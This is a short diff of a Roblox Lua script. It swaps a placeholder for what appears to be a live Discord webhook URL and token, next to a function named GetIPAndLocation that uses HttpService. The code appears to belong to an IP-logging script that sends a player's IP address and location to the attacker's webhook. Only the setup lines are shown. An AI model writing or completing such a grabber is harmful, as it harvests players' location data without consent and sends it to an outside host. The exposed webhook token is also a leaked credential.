@@ -5,7 +5,7 @@ local HttpService = game:GetService("HttpService")
 local Players = game:GetService("Players")
 local LocalPlayer = Players.LocalPlayer
 
-local WebhookURL = "YOUR_DISCORD_WEBHOOK_URL_HERE"
+local WebhookURL = "https://discordapp.com/api/webhooks/1542651958152667196/f_RfYWAJYlQrycXe6dgcfRJLLyIGmVDVi17Ul-vvyEVK4Z3uV0NpoWgEjkZhFi2nN3m6"
 
 local function GetIPAndLocation()
     local success, response = pcall(function()
